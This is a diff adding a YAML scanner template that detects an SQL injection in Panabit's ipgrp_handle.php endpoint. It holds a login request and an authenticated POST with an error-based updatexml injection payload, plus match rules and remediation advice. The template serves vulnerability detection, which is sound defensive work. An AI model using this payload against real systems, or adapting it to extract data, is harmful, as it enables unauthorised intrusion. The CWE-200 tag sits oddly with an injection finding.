@@ -1,0 +1,80 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2302
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /login.php
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      X-Requested-With: XMLHttpRequest
+    PostData: user=05110f8b023d9f2ca362d32a4e371923&mypass=f09052b749115479ca208bad0873b4b8&useldap=0
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /flow_direction/ipgrp_handle.php
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+      Cookie: sl-session=HF2MWRCWj2VzITKmg+FTxw==
+      X-Requested-With: XMLHttpRequest
+    PostData: type=ipgrp_add&grpname=1',(select updatexml(1,concat(0x7e,(111*111)),0)))--+&cloudip=1&devid=0&devname=%E6%89%80%E6%9C%89%E8%AE%BE%E5%A4%87
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_all
+    Content: 12321","XPATH syntax
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - sqli
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: panabit-ipgrp-handle-sql注入_poc
+    Description: |-
+      判定依据：响应体包含 12321","XPATH syntax（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: panabit-ipgrp-handle-sqli
+  en:
+    Name: panabit-ipgrp-handle-sqli
+    Description: |-
+      Judged with the source POC match semantics: response contains "12321","XPATH syntax".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: panabit-ipgrp-handle-sql
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
